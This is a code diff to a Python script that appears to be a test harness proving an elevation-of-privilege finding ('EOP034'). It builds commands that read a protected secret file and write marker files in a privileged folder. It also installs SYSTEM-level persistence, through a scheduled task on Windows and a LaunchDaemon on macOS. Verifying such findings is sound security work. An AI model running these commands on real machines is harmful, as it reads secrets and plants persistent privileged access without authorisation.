@@ -343,12 +343,12 @@ def unix_canary_cmd(marker):
 
 
 def windows_canary_cmd(marker_name):
+    # Concatenation (not %-formatting): Windows environment references use %VAR%.
     return (
         "echo WHOAMI_BEGIN & whoami & echo WHOAMI_END & echo SECRET_BEGIN & "
         "type \"%EOP034_PRIV_SECRET%\" 2>&1 & echo SECRET_END & "
-        "echo EOP034-R2-ROOT-MARKER> \"%EOP034_PRIV_OUT%\\%s\" 2>nul & "
-        "if exist \"%EOP034_PRIV_OUT%\\%s\" (echo WRITE_OK) else (echo WRITE_DENIED)"
-        % (marker_name, marker_name)
+        "echo EOP034-R2-ROOT-MARKER> \"%EOP034_PRIV_OUT%\\" + marker_name + "\" 2>nul & "
+        "if exist \"%EOP034_PRIV_OUT%\\" + marker_name + "\" (echo WRITE_OK) else (echo WRITE_DENIED)"
     )
 
 
@@ -389,21 +389,16 @@ def persistence_commands(args, runtime):
     """Commands installed through the owner diagnostic runner (app identity)."""
     proof_suffix = runtime
     if args.os == "windows":
-        bat_b64 = base64.b64encode((
-            "@echo off\r\n"
-            "whoami > \"%s\\persist-proof.txt\"\r\n"
-            "echo EOP034-R2-PERSIST >> \"%s\\persist-proof.txt\"\r\n"
-        ).encode() % (args.priv_out.encode(), args.priv_out.encode())).decode()
-        bat_path = os.path.join(args.workdir, "persist-proof.cmd")
+        persist_exe = os.path.join(os.path.dirname(os.path.dirname(args.dll)), "persist",
+                                   "EOP034R2.PersistProof.exe")
         task = "EOP034R2Persist"
         cmd = (
-            "powershell -NoProfile -Command \"[IO.File]::WriteAllBytes('%s',[Convert]::FromBase64String('%s'))\" && "
-            "schtasks /Create /TN %s /TR \"cmd.exe /c %s\" /SC MINUTE /MO 1 /RU SYSTEM /RL HIGHEST /F && "
+            "schtasks /Create /TN %s /TR %s /SC MINUTE /MO 1 /RU SYSTEM /RL HIGHEST /F && "
             "schtasks /Run /TN %s && echo PERSIST_INSTALLED || echo PERSIST_DENIED"
-            % (bat_path, bat_b64, task, bat_path, task)
+            % (task, persist_exe, task)
         )
         cleanup = ["schtasks.exe", "/Delete", "/TN", task, "/F"]
-        return cmd, cleanup, bat_path
+        return cmd, cleanup, persist_exe
     if args.os == "darwin" or args.os == "macos":
         plist = "/Library/LaunchDaemons/dev.eop034.r2.persist.plist"
         script = "date -u +%%s > %s/persist-proof.txt; echo uid=$(id -u) >> %s/persist-proof.txt" % (
